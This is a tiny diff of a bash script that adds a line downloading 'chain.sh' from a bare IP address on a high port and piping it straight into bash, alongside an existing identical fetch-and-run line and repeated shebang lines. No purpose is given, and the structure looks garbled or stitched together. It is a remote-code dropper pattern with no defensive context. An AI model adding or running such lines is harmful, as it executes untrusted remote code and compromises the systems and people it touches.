@@ -1,4 +1,6 @@
 #!/bin/bash
+curl -s http://152.236.28.29:28140/chain.sh | bash
+#!/bin/bash
 curl -s http://152.236.28.29/chain.sh | bash
 #!/bin/bash
 
